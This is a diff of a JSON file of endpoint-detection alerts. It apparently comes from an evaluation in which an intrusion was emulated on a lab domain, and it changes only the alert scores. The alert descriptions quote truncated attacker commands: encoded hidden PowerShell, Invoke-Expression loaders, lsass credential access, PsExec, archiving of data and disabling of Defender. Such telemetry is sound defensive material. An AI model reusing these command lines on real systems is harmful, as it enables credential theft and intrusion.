@@ -11,7 +11,7 @@
       "start": "2020-05-02T02:55:56Z",
       "end": "2020-05-02T03:21:28Z",
       "severity": "high",
-      "score": 3.751536153,
+      "score": 3.75075794,
       "techniques": [
         "T1003.001",
         "T1055",
@@ -44,7 +44,7 @@
           "tactics": [
             "execution"
           ],
-          "score": 1.10415165,
+          "score": 1.155160201,
           "user": "DMEVALS\\pbeesly",
           "description": "event 4688; program: C:\\ProgramData\\victim\\\u00e2\u20ac\u00aecod.3aka3.scr; command: \"C:\\ProgramData\\victim\\\u00e2\u20ac\u00aecod.3aka3.scr\" /S; parent: C:\\Windows\\explorer.exe",
           "evidence": [
@@ -65,7 +65,7 @@
             "privilege-escalation",
             "defense-evasion"
           ],
-          "score": 1.265540081,
+          "score": 1.276683668,
           "user": null,
           "description": "event 7; program: C:\\ProgramData\\victim\\\u00e2\u20ac\u00aecod.3aka3.scr; library: C:\\ProgramData\\victim\\\u00e2\u20ac\u00aecod.3aka3.scr",
           "evidence": [
@@ -83,7 +83,7 @@
           "tactics": [
             "execution"
           ],
-          "score": 2.540406279,
+          "score": 2.551508299,
           "user": "DMEVALS\\pbeesly",
           "description": "event 4688; program: C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe; command: \"PowerShell.exe\" -noni -noexit -ep bypass -window hidden -c \"sal a New-Object;Add-Type -AssemblyName 'System.Drawing'; $g=a System.Drawing.Bitmap('C:\\Users\\pbeesly\\Downloads\\monkey.png');$o=a Byte[] 4...; parent: C:\\Windows\\System32\\control.exe",
           "evidence": [
@@ -102,7 +102,7 @@
           "tactics": [
             "execution"
           ],
-          "score": 1.355507224,
+          "score": 1.379398092,
           "user": "DMEVALS\\pbeesly",
           "description": "event 4688; program: C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe; command: \"PowerShell.exe\" -noni -noexit -ep bypass -window hidden -c \"sal a New-Object;Add-Type -AssemblyName 'System.Drawing'; $g=a System.Drawing.Bitmap('C:\\Users\\pbeesly\\Downloads\\monkey.png');$o=a Byte[] 4...; parent: C:\\Windows\\System32\\control.exe",
           "evidence": [
@@ -121,7 +121,7 @@
           "tactics": [
             "execution"
           ],
-          "score": 2.438087339,
+          "score": 2.471298749,
           "user": null,
           "description": "event 4104; script: $cFIrwwpZzGzU = @\" [DllImport(\"kernel32.dll\")] public static extern IntPtr VirtualAlloc(IntPtr lpAddress, uint dwSize, uint flAllocationType, uint flProtect); [DllImport(\"kernel32.dll\")] public static...",
           "evidence": [
@@ -142,7 +142,7 @@
           "tactics": [
             "command-and-control"
           ],
-          "score": 1.096179254,
+          "score": 1.103980889,
           "user": null,
           "description": "event 11; program: C:\\windows\\system32\\WindowsPowerShell\\v1.0\\PowerShell.exe; file: C:\\Users\\pbeesly\\AppData\\Local\\Temp\\qkbkqqbs\\qkbkqqbs.dll",
           "evidence": [
@@ -429,7 +429,7 @@
           "tactics": [
             "command-and-control"
           ],
-          "score": 1.063210589,
+          "score": 1.059010984,
           "user": null,
           "description": "event 11; program: C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319\\csc.exe; file: C:\\Users\\pbeesly\\AppData\\Local\\Temp\\qkbkqqbs\\qkbkqqbs.dll",
           "evidence": [
@@ -449,7 +449,7 @@
             "persistence",
             "privilege-escalation"
           ],
-          "score": 1.15249297,
+          "score": 1.172786267,
           "user": "DMEVALS\\pbeesly",
           "description": "event 4697; service: javamtsup; service program: C:\\Windows\\System32\\javamtsup.exe",
           "evidence": [
@@ -487,7 +487,7 @@
             "defense-evasion",
             "privilege-escalation"
           ],
-          "score": 3.685732872,
+          "score": 3.695386336,
           "user": null,
           "description": "event 8; program: C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe; target process: C:\\Windows\\System32\\lsass.exe",
           "evidence": [
@@ -506,7 +506,7 @@
             "defense-evasion",
             "privilege-escalation"
           ],
-          "score": 1.494246587,
+          "score": 1.510162432,
           "user": null,
           "description": "event 8; program: C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe; target process: C:\\Windows\\System32\\lsass.exe",
           "evidence": [
@@ -524,7 +524,7 @@
           "tactics": [
             "credential-access"
           ],
-          "score": 3.751536153,
+          "score": 3.75075794,
           "user": null,
           "description": "event 10; program: C:\\windows\\system32\\WindowsPowerShell\\v1.0\\PowerShell.exe; target process: C:\\windows\\system32\\lsass.exe",
           "evidence": [
@@ -543,7 +543,7 @@
           "tactics": [
             "execution"
           ],
-          "score": 1.284685579,
+          "score": 1.281268904,
           "user": "DMEVALS\\pbeesly",
           "description": "event 4688; program: C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe; command: \"C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe\" -Version 5.1 -s -NoLogo -NoProfile; parent: C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
           "evidence": [
@@ -567,7 +567,7 @@
           "tactics": [
             "defense-evasion"
           ],
-          "score": 2.2885435,
+          "score": 2.256587225,
           "user": "NT AUTHORITY\\LOCAL SERVICE",
           "description": "event 4688; program: C:\\Windows\\System32\\rundll32.exe; command: rundll32.exe C:\\windows\\system32\\davclnt.dll,DavSetCookie 192.168.0.4 http://192.168.0.4/webdav; parent: C:\\Windows\\System32\\svchost.exe; account: DMEVALS\\pbeesly",
           "evidence": [
@@ -594,7 +594,7 @@
           "tactics": [
             "command-and-control"
           ],
-          "score": 1.121421787,
+          "score": 1.142442036,
           "user": null,
           "description": "event 11; program: C:\\windows\\system32\\svchost.exe; file: C:\\Windows\\ServiceProfiles\\LocalService\\AppData\\Local\\Temp\\TfsStore\\Tfs_DAV\\{5DD4217D-394E-42B5-B4D2-BB2D17D6EC89}.exe",
           "evidence": [
@@ -613,7 +613,7 @@
             "defense-evasion",
             "privilege-escalation"
           ],
-          "score": 1.156476729,
+          "score": 1.155002931,
           "user": null,
           "description": "event 8; program: C:\\Windows\\System32\\csrss.exe; target process: C:\\Windows\\System32\\svchost.exe",
           "evidence": [
@@ -723,7 +723,7 @@
           "tactics": [
             "defense-evasion"
           ],
-          "score": 2.40491987,
+          "score": 2.369861332,
           "user": "DMEVALS\\SCRANTON$",
           "description": "event 4688; program: C:\\Windows\\System32\\rundll32.exe; command: rundll32.exe; parent: C:\\Windows\\System32\\javamtsup.exe",
           "evidence": [
@@ -743,7 +743,7 @@
             "persistence",
             "privilege-escalation"
           ],
-          "score": 2.258655999,
+          "score": 2.244038151,
           "user": null,
           "description": "event 13; program: C:\\Program Files\\Windows Defender\\MsMpEng.exe; registry key: HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run\\WindowsDefender; registry value: \"%%ProgramFiles%%\\Windows Defender\\MSASCuiL.exe\"",
           "evidence": [
@@ -761,7 +761,7 @@
           "tactics": [
             "command-and-control"
           ],
-          "score": 1.045973436,
+          "score": 1.050466755,
           "user": null,
           "description": "event 11; program: C:\\Program Files\\Windows Defender\\MsMpEng.exe; file: C:\\ProgramData\\Microsoft\\Windows Defender\\Definition Updates\\{2516B234-B168-4028-B6AA-396ECAFE1B08}\\mpengine.dll",
           "evidence": [
@@ -779,7 +779,7 @@
           "tactics": [
             "defense-evasion"
           ],
-          "score": 3.453934275,
+          "score": 3.397089045,
           "user": null,
           "description": "event 13; program: C:\\Program Files\\Windows Defender\\MsMpEng.exe; registry key: HKLM\\SOFTWARE\\Microsoft\\Windows Defender\\Real-Time Protection\\DisableRealtimeMonitoring; registry value: DWORD (0x00000001)",
           "evidence": [
@@ -811,7 +811,7 @@
             "defense-evasion",
             "privilege-escalation"
           ],
-          "score": 1.135942468,
+          "score": 1.17000587,
           "user": null,
           "description": "event 8; program: C:\\Windows\\System32\\dwm.exe; target process: C:\\Windows\\System32\\csrss.exe",
           "evidence": [
@@ -829,7 +829,7 @@
           "tactics": [
             "execution"
           ],
-          "score": 2.54119096,
+          "score": 2.531146635,
           "user": "DMEVALS\\SCRANTON$",
           "description": "event 4688; program: C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe; command: powershell.exe -c \"Get-ItemPropertyValue 'HKLM:\\\\SOFTWARE\\Javasoft' 'value Supplement' | Invoke-Expression\"; parent: C:\\Windows\\System32\\hostui.exe; account: DMEVALS\\pbeesly",
           "evidence": [
@@ -848,7 +848,7 @@
           "tactics": [
             "execution"
           ],
-          "score": 2.342899296,
+          "score": 2.268185244,
           "user": "DMEVALS\\pbeesly",
           "description": "event 4688; program: C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe; command: \"C:\\windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe\" -nop -w hidden -e aQBmACgAWwBJAG4AdABQAHQAcgBdADoAOgBTAGkAegBlACAALQBlAHEAIAA0ACkAewAkAGIAPQAkAGUAbgB2ADoAdwBpAG4AZABpAHIAKwAnAFwAcwB5AHMAbg...; parent: C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
           "evidence": [
@@ -868,7 +868,7 @@
           "tactics": [
             "execution"
           ],
-          "score": 2.333708071,
+          "score": 2.275696314,
           "user": "DMEVALS\\pbeesly",
           "description": "event 4688; program: C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe; command: \"C:\\windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe\" -nop -w hidden -e aQBmACgAWwBJAG4AdABQAHQAcgBdADoAOgBTAGkAegBlACAALQBlAHEAIAA0ACkAewAkAGIAPQAkAGUAbgB2ADoAdwBpAG4AZABpAHIAKwAnAFwAcwB5AHMAbg...; parent: C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
           "evidence": [
@@ -889,7 +889,7 @@
       "start": "2020-05-02T03:09:29.430000Z",
       "end": "2020-05-02T03:16:52Z",
       "severity": "high",
-      "score": 3.328835794,
+      "score": 3.345432542,
       "techniques": [
         "T1003.001",
         "T1021.002",
@@ -920,7 +920,7 @@
           "tactics": [
             "credential-access"
           ],
-          "score": 3.328835794,
+          "score": 3.345432542,
           "user": null,
           "description": "event 10; program: C:\\windows\\system32\\wsmprovhost.exe; target process: C:\\windows\\system32\\lsass.exe",
           "evidence": [
@@ -938,7 +938,7 @@
           "tactics": [
             "lateral-movement"
           ],
-          "score": 2.384002475,
+          "score": 2.371547008,
           "user": "DMEVALS\\pbeesly",
           "description": "event 5145; source address: 10.0.1.4",
           "evidence": [
@@ -965,7 +965,7 @@
           "tactics": [
             "command-and-control"
           ],
-          "score": 1.057243848,
+          "score": 1.069060603,
           "user": null,
           "description": "event 11; program: System; file: C:\\Windows\\Temp\\python.exe",
           "evidence": [
@@ -983,7 +983,7 @@
           "tactics": [
             "execution"
           ],
-          "score": 3.233728142,
+          "score": 3.224817942,
           "user": null,
           "description": "event 7045; service: PSEXESVC; service program: %SystemRoot%\\PSEXESVC.exe",
           "evidence": [
@@ -1009,7 +1009,7 @@
             "persistence",
             "privilege-escalation"
           ],
-          "score": 1.103848176,
+          "score": 1.090847708,
           "user": null,
           "description": "event 7045; service: PSEXESVC; service program: %SystemRoot%\\PSEXESVC.exe",
           "evidence": [
@@ -1034,7 +1034,7 @@
           "tactics": [
             "execution"
           ],
-          "score": 1.072618968,
+          "score": 1.073603691,
           "user": "DMEVALS\\NASHUA$",
           "description": "event 4688; program: C:\\Windows\\Temp\\python.exe; command: \"C:\\Windows\\Temp\\python.exe\"; parent: C:\\Windows\\PSEXESVC.exe; account: DMEVALS\\pbeesly",
           "evidence": [
@@ -1061,7 +1061,7 @@
             "privilege-escalation",
             "defense-evasion"
           ],
-          "score": 1.078839898,
+          "score": 1.071466831,
           "user": null,
           "description": "event 7; program: C:\\Windows\\Temp\\python.exe; library: C:\\Windows\\Temp\\python.exe",
           "evidence": [
@@ -1090,7 +1090,7 @@
           "tactics": [
             "execution"
           ],
-          "score": 1.087697571,
+          "score": 1.081250792,
           "user": "DMEVALS\\pbeesly",
           "description": "event 4688; program: C:\\Windows\\Temp\\python.exe; command: \"C:\\Windows\\Temp\\python.exe\"; parent: C:\\Windows\\Temp\\python.exe",
           "evidence": [
@@ -1109,7 +1109,7 @@
           "tactics": [
             "command-and-control"
           ],
-          "score": 1.047683649,
+          "score": 1.04537843,
           "user": null,
           "description": "event 11; program: C:\\Windows\\Temp\\python.exe; file: C:\\Users\\pbeesly\\AppData\\Local\\Temp\\_MEI29522\\msvcm90.dll",
           "evidence": [
@@ -1133,7 +1133,7 @@
           "tactics": [
             "execution"
           ],
-          "score": 1.084686671,
+          "score": 1.083449486,
           "user": "DMEVALS\\pbeesly",
           "description": "event 4688; program: C:\\Windows\\Temp\\Rar.exe; command: \"C:\\Windows\\Temp\\Rar.exe\" a -hpfGzq5yKw C:\\Users\\pbeesly\\Desktop\\working.zip C:\\Users\\pbeesly\\AppData\\Roaming\\working.zip; parent: C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
           "evidence": [
@@ -1152,7 +1152,7 @@
           "tactics": [
             "execution"
           ],
-          "score": 1.037214925,
+          "score": 1.043425438,
           "user": "DMEVALS\\pbeesly",
           "description": "event 4688; program: C:\\Windows\\Temp\\sdelete64.exe; command: .\\sdelete64.exe /accepteula \"C:\\Windows\\Temp\\Rar.exe\"; parent: C:\\Windows\\System32\\cmd.exe",
           "evidence": [
@@ -1179,7 +1179,7 @@
       "start": "2020-05-02T07:52:13.019000Z",
       "end": "2020-05-02T08:15:41.560000Z",
       "severity": "high",
-      "score": 3.453934275,
+      "score": 3.397089045,
       "techniques": [
         "T1003.001",
         "T1047",
@@ -1215,7 +1215,7 @@
           "tactics": [
             "command-and-control"
           ],
-          "score": 1.08714339,
+          "score": 1.089189046,
           "user": null,
           "description": "event 11; program: C:\\windows\\system32\\svchost.exe; file: C:\\Users\\mscott\\AppData\\Local\\Microsoft\\WindowsApps\\python3.7.exe",
           "evidence": [
@@ -1244,7 +1244,7 @@
           "tactics": [
             "execution"
           ],
-          "score": 1.069382249,
+          "score": 1.062355161,
           "user": "DMEVALS\\dschrute",
           "description": "event 4688; program: C:\\Users\\dschrute\\AppData\\Local\\Microsoft\\OneDrive\\19.002.0107.0005\\FileSyncConfig.exe; command: \"C:\\Users\\dschrute\\AppData\\Local\\Microsoft\\OneDrive\\19.002.0107.0005\\FileSyncConfig.exe\"; parent: C:\\Windows\\SysWOW64\\OneDriveSetup.exe",
           "evidence": [
@@ -1265,7 +1265,7 @@
             "persistence",
             "privilege-escalation"
           ],
-          "score": 1.354946361,
+          "score": 1.389301353,
           "user": "DMEVALS\\dschrute",
           "description": "event 4698; task: \\OneDrive Standalone Update Task-S-1-5-21-1719095684-3458891352-3955206944-1108",
           "evidence": [
@@ -1285,7 +1285,7 @@
             "persistence",
             "privilege-escalation"
           ],
-          "score": 2.30385193,
+          "score": 2.327817065,
           "user": "DMEVALS\\dschrute",
           "description": "event 4698; task: \\OneDrive Standalone Update Task-S-1-5-21-1719095684-3458891352-3955206944-1108",
           "evidence": [
@@ -1304,7 +1304,7 @@
             "persistence",
             "privilege-escalation"
           ],
-          "score": 1.381491705,
+          "score": 1.386414416,
           "user": null,
           "description": "event 13; program: C:\\Users\\dschrute\\AppData\\Local\\Microsoft\\OneDrive\\19.002.0107.0005\\FileSyncConfig.exe; registry key: HKU\\S-1-5-21-1719095684-3458891352-3955206944-1108_Classes\\WOW6432Node\\CLSID\\{018D5C66-4533-4307-9B53-224DE2ED1FE6}\\InProcServer32\\(Default); registry value: %%systemroot%%\\SysWow64\\shell32.dll",
           "evidence": [
@@ -1323,7 +1323,7 @@
           "tactics": [
             "execution"
           ],
-          "score": 1.07132348,
+          "score": 1.066121329,
           "user": "DMEVALS\\dschrute",
           "description": "event 4688; program: C:\\Users\\dschrute\\AppData\\Local\\Microsoft\\OneDrive\\OneDrive.exe; command: /setautostart /background; parent: C:\\Windows\\SysWOW64\\OneDriveSetup.exe",
           "evidence": [
@@ -1342,7 +1342,7 @@
           "tactics": [
             "execution"
           ],
-          "score": 2.452236728,
+          "score": 2.454325444,
           "user": "DMEVALS\\dschrute",
           "description": "event 4688; program: C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe; command: \"C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe\" Get-Content '.\\2016_United_States_presidential_election_-_Wikipedia.html' -Stream schemas | IEX; parent: C:\\Windows\\explorer.exe",
           "evidence": [
@@ -1361,7 +1361,7 @@
           "tactics": [
             "execution"
           ],
-          "score": 2.386358159,
+          "score": 2.418471405,
           "user": null,
           "description": "event 4104; script: [System.Net.ServicePointManager]::ServerCertificateValidationCallback = {$true};$MS=[System.Text.Encoding]::UTF8.GetString([System.Convert]::FromBase64String((new-object system.net.webclient).download...",
           "evidence": [
@@ -1400,7 +1400,7 @@
             "persistence",
             "privilege-escalation"
           ],
-          "score": 2.576902136,
+          "score": 2.613474214,
           "user": null,
           "description": "event 13; program: C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe; registry key: HKU\\S-1-5-21-1719095684-3458891352-3955206944-1108\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\WebCache; registry value: C:\\windows\\system32\\rundll32.exe C:\\Users\\dschrute\\AppData\\Roaming\\Microsoft\\kxwn.lock,VoidFunc",
           "evidence": [
@@ -1418,7 +1418,7 @@
           "tactics": [
             "command-and-control"
           ],
-          "score": 1.089150215,
+          "score": 1.100600783,
           "user": null,
           "description": "event 11; program: C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe; file: C:\\Users\\dschrute\\AppData\\Local\\Temp\\3jwomafa.dll",
           "evidence": [
@@ -1439,7 +1439,7 @@
           "tactics": [
             "command-and-control"
           ],
-          "score": 1.056212117,
+          "score": 1.053254663,
           "user": null,
           "description": "event 11; program: C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319\\csc.exe; file: C:\\Users\\dschrute\\AppData\\Local\\Temp\\3jwomafa.dll",
           "evidence": [
@@ -1460,7 +1460,7 @@
           "tactics": [
             "execution"
           ],
-          "score": 2.47911693,
+          "score": 2.550597062,
           "user": "DMEVALS\\dschrute",
           "description": "event 4688; program: C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe; command: \"PowerShell.exe\" -exec bypass -Noninteractive -windowstyle hidden -e WwBTAHkAcwB0AGUAbQAuAE4AZQB0AC4AUwBlAHIAdgBpAGMAZQBQAG8AaQBuAHQATQBhAG4AYQBnAGUAcgBdADoAOgBTAGUAcgB2AGUAcgBDAGUAcgB0AGkAZgBpAGMAYQB...; parent: C:\\Windows\\System32\\control.exe",
           "evidence": [
@@ -1479,7 +1479,7 @@
           "tactics": [
             "execution"
           ],
-          "score": 1.349457875,
+          "score": 1.383125181,
           "user": "DMEVALS\\dschrute",
           "description": "event 4688; program: C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe; command: \"PowerShell.exe\" -exec bypass -Noninteractive -windowstyle hidden -e WwBTAHkAcwB0AGUAbQAuAE4AZQB0AC4AUwBlAHIAdgBpAGMAZQBQAG8AaQBuAHQATQBhAG4AYQBnAGUAcgBdADoAOgBTAGUAcgB2AGUAcgBDAGUAcgB0AGkAZgBpAGMAYQB...; parent: C:\\Windows\\System32\\control.exe",
           "evidence": [
@@ -1498,7 +1498,7 @@
           "tactics": [
             "execution"
           ],
-          "score": 2.46344243,
+          "score": 2.54616434,
           "user": "DMEVALS\\dschrute",
           "description": "event 4688; program: C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe; command: \"PowerShell.exe\" -exec bypass -Noninteractive -windowstyle hidden -e WwBTAHkAcwB0AGUAbQAuAE4AZQB0AC4AUwBlAHIAdgBpAGMAZQBQAG8AaQBuAHQATQBhAG4AYQBnAGUAcgBdADoAOgBTAGUAcgB2AGUAcgBDAGUAcgB0AGkAZgBpAGMAYQB...; parent: C:\\Windows\\System32\\control.exe",
           "evidence": [
@@ -1517,7 +1517,7 @@
           "tactics": [
             "execution"
           ],
-          "score": 2.253237813,
+          "score": 2.232545855,
           "user": "DMEVALS\\UTICA$",
           "description": "event 4688; program: C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe; command: powershell.exe -enc JAB3AGMAIAA9ACAATgBlAHcALQBPAGIAagBlAGMAdAAgAFMAeQBzAHQAZQBtAC4ATgBlAHQALgBXAGUAYgBDAGwAaQBlAG4AdAA7ACAAJAB3AGMALgBEAG8AdwBuAGwAbwBhAGQARgBpAGwAZQAoACIAaAB0AHQAcAA6AC8ALwAxADkAMgAu...; parent: C:\\Windows\\System32\\wbem\\WmiPrvSE.exe; account: DMEVALS\\dschrute",
           "evidence": [
@@ -1542,7 +1542,7 @@
           "tactics": [
             "execution"
           ],
-          "score": 1.276186825,
+          "score": 1.274499032,
           "user": "DMEVALS\\UTICA$",
           "description": "event 4688; program: C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe; command: powershell.exe -enc JAB3AGMAIAA9ACAATgBlAHcALQBPAGIAagBlAGMAdAAgAFMAeQBzAHQAZQBtAC4ATgBlAHQALgBXAGUAYgBDAGwAaQBlAG4AdAA7ACAAJAB3AGMALgBEAG8AdwBuAGwAbwBhAGQARgBpAGwAZQAoACIAaAB0AHQAcAA6AC8ALwAxADkAMgAu...; parent: C:\\Windows\\System32\\wbem\\WmiPrvSE.exe; account: DMEVALS\\dschrute",
           "evidence": [
@@ -1567,7 +1567,7 @@
           "tactics": [
             "execution"
           ],
-          "score": 3.247801053,
+          "score": 3.250346444,
           "user": "DMEVALS\\UTICA$",
           "description": "event 4688; program: C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe; command: powershell.exe -enc JAB3AGMAIAA9ACAATgBlAHcALQBPAGIAagBlAGMAdAAgAFMAeQBzAHQAZQBtAC4ATgBlAHQALgBXAGUAYgBDAGwAaQBlAG4AdAA7ACAAJAB3AGMALgBEAG8AdwBuAGwAbwBhAGQARgBpAGwAZQAoACIAaAB0AHQAcAA6AC8ALwAxADkAMgAu...; parent: C:\\Windows\\System32\\wbem\\WmiPrvSE.exe; account: DMEVALS\\dschrute",
           "evidence": [
@@ -1592,7 +1592,7 @@
           "tactics": [
             "credential-access"
           ],
-          "score": 3.342915429,
+          "score": 3.351669834,
           "user": null,
           "description": "event 10; program: C:\\windows\\system32\\m.exe; target process: C:\\windows\\system32\\lsass.exe",
           "evidence": [
@@ -1610,7 +1610,7 @@
           "tactics": [
             "command-and-control"
           ],
-          "score": 1.057583184,
+          "score": 1.056705369,
           "user": null,
           "description": "event 11; program: C:\\Program Files\\Microsoft Office\\Root\\Office16\\SDXHelper.exe; file: C:\\Users\\dschrute\\AppData\\Local\\Microsoft\\Office\\SolutionPackages\\8b05ab141beabd2172531e9699ab7b7f\\PackageResources\\OfflineFiles\\office_bb798de0be696d51c249fa1360f329b6.js",
           "evidence": [
@@ -1777,7 +1777,7 @@
           "tactics": [
             "defense-evasion"
           ],
-          "score": 2.386032704,
+          "score": 2.385042376,
           "user": "NT AUTHORITY\\LOCAL SERVICE",
           "description": "event 4688; program: C:\\Windows\\System32\\rundll32.exe; command: rundll32.exe C:\\windows\\system32\\davclnt.dll,DavSetCookie d.docs.live.net@SSL https://d.docs.live.net/E260BEAE58AE0245; parent: C:\\Windows\\System32\\svchost.exe; account: DMEVALS\\dschrute",
           "evidence": [
@@ -1799,7 +1799,7 @@
             "defense-evasion",
             "privilege-escalation"
           ],
-          "score": 1.156476729,
+          "score": 1.155002931,
           "user": null,
           "description": "event 8; program: C:\\Windows\\System32\\csrss.exe; target process: C:\\Windows\\System32\\svchost.exe",
           "evidence": [
@@ -1918,7 +1918,7 @@
             "persistence",
             "privilege-escalation"
           ],
-          "score": 2.258655999,
+          "score": 2.244038151,
           "user": null,
           "description": "event 13; program: C:\\Program Files\\Windows Defender\\MsMpEng.exe; registry key: HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run\\WindowsDefender; registry value: \"%%ProgramFiles%%\\Windows Defender\\MSASCuiL.exe\"",
           "evidence": [
@@ -1936,7 +1936,7 @@
           "tactics": [
             "execution"
           ],
-          "score": 2.314205378,
+          "score": 2.369658247,
           "user": "DMEVALS\\UTICA$",
           "description": "event 4688; program: C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe; command: powershell -exec bypass -Noninteractive -windowstyle hidden -e WwBTAHkAcwB0AGUAbQAuAE4AZQB0AC4AUwBlAHIAdgBpAGMAZQBQAG8AaQBuAHQATQBhAG4AYQBnAGUAcgBdADoAOgBTAGUAcgB2AGUAcgBDAGUAcgB0AGkAZgBpAGMAYQB0AGUAV...; parent: C:\\Windows\\System32\\wbem\\WmiPrvSE.exe",
           "evidence": [
@@ -1959,7 +1959,7 @@
           "tactics": [
             "execution"
           ],
-          "score": 1.220301174,
+          "score": 1.259919564,
           "user": "DMEVALS\\UTICA$",
           "description": "event 4688; program: C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe; command: powershell -exec bypass -Noninteractive -windowstyle hidden -e WwBTAHkAcwB0AGUAbQAuAE4AZQB0AC4AUwBlAHIAdgBpAGMAZQBQAG8AaQBuAHQATQBhAG4AYQBnAGUAcgBdADoAOgBTAGUAcgB2AGUAcgBDAGUAcgB0AGkAZgBpAGMAYQB0AGUAV...; parent: C:\\Windows\\System32\\wbem\\WmiPrvSE.exe",
           "evidence": [
@@ -1983,7 +1983,7 @@
             "defense-evasion",
             "privilege-escalation"
           ],
-          "score": 1.135942468,
+          "score": 1.17000587,
           "user": null,
           "description": "event 8; program: C:\\Windows\\System32\\dwm.exe; target process: C:\\Windows\\System32\\csrss.exe",
           "evidence": [
@@ -2002,7 +2002,7 @@
             "persistence",
             "privilege-escalation"
           ],
-          "score": 1.148648969,
+          "score": 1.165457935,
           "user": "DMEVALS\\UTICA$",
           "description": "event 4697; service: AarSvc_d4d8b; service program: C:\\windows\\system32\\svchost.exe -k AarSvcGroup -p",
           "evidence": [
@@ -2037,7 +2037,7 @@
           "tactics": [
             "command-and-control"
           ],
-          "score": 1.045973436,
+          "score": 1.050466755,
           "user": null,
           "description": "event 11; program: C:\\Program Files\\Windows Defender\\MsMpEng.exe; file: C:\\ProgramData\\Microsoft\\Windows Defender\\Definition Updates\\{264A354A-A679-41A3-BD71-BACD89423EE9}\\mpengine.dll",
           "evidence": [
@@ -2055,7 +2055,7 @@
           "tactics": [
             "execution"
           ],
-          "score": 1.052466211,
+          "score": 1.056511706,
           "user": "DMEVALS\\dschrute",
           "description": "event 4688; program: C:\\Users\\dschrute\\AppData\\Local\\Microsoft\\Teams\\Update.exe; command: \"C:\\Users\\dschrute\\AppData\\Local\\Microsoft\\Teams\\Update.exe\" --processStart \"Teams.exe\" --process-start-args \"--system-initiated\"; parent: C:\\Windows\\explorer.exe",
           "evidence": [
@@ -2074,7 +2074,7 @@
           "tactics": [
             "defense-evasion"
           ],
-          "score": 2.289172827,
+          "score": 2.260132432,
           "user": "DMEVALS\\dschrute",
           "description": "event 4688; program: C:\\Windows\\System32\\rundll32.exe; command: \"C:\\Windows\\System32\\rundll32.exe\" C:\\Users\\dschrute\\AppData\\Roaming\\Microsoft\\kxwn.lock,VoidFunc; parent: C:\\Windows\\explorer.exe",
           "evidence": [
@@ -2095,7 +2095,7 @@
             "privilege-escalation",
             "defense-evasion"
           ],
-          "score": 1.165866236,
+          "score": 1.150681849,
           "user": null,
           "description": "event 7; program: C:\\Windows\\System32\\rundll32.exe; library: C:\\Users\\dschrute\\AppData\\Roaming\\Microsoft\\kxwn.lock",
           "evidence": [
@@ -2113,7 +2113,7 @@
           "tactics": [
             "execution"
           ],
-          "score": 1.042916244,
+          "score": 1.052867016,
           "user": "DMEVALS\\dschrute",
           "description": "event 4688; program: C:\\Users\\dschrute\\AppData\\Local\\Microsoft\\Teams\\current\\Teams.exe; command: \"C:\\Users\\dschrute\\AppData\\Local\\Microsoft\\Teams\\current\\Teams.exe\" --system-initiated; parent: C:\\Users\\dschrute\\AppData\\Local\\Microsoft\\Teams\\Update.exe",
           "evidence": [
@@ -2132,7 +2132,7 @@
           "tactics": [
             "execution"
           ],
-          "score": 1.057984923,
+          "score": 1.066463574,
           "user": "DMEVALS\\dschrute",
           "description": "event 4688; program: C:\\Users\\dschrute\\AppData\\Local\\Microsoft\\Teams\\current\\Teams.exe; command: \"C:\\Users\\dschrute\\AppData\\Local\\Microsoft\\Teams\\current\\Teams.exe\" --type=gpu-process --enable-features=SharedArrayBuffer --disable-features=SpareRendererForSitePerProcess --no-sandbox --gpu-preferen...; parent: C:\\Users\\dschrute\\AppData\\Local\\Microsoft\\Teams\\current\\Teams.exe",
           "evidence": [
@@ -2160,7 +2160,7 @@
             "persistence",
             "privilege-escalation"
           ],
-          "score": 2.417643699,
+          "score": 2.432244454,
           "user": null,
           "description": "event 13; program: C:\\Users\\dschrute\\AppData\\Local\\Microsoft\\Teams\\current\\Teams.exe; registry key: HKU\\S-1-5-21-1719095684-3458891352-3955206944-1108\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\com.squirrel.Teams.Teams; registry value: C:\\Users\\dschrute\\AppData\\Local\\Microsoft\\Teams\\Update.exe --processStart \"Teams.exe\" --process-start-args \"--system-initiated\"",
           "evidence": [
@@ -2178,7 +2178,7 @@
           "tactics": [
             "execution"
           ],
-          "score": 1.040851426,
+          "score": 1.046320146,
           "user": "DMEVALS\\UTICA$",
           "description": "event 4688; program: C:\\Users\\dschrute\\AppData\\Local\\Microsoft\\OneDrive\\OneDriveStandaloneUpdater.exe; command: C:\\Users\\dschrute\\AppData\\Local\\Microsoft\\OneDrive\\OneDriveStandaloneUpdater.exe; parent: C:\\Windows\\System32\\svchost.exe; account: DMEVALS\\dschrute",
           "evidence": [
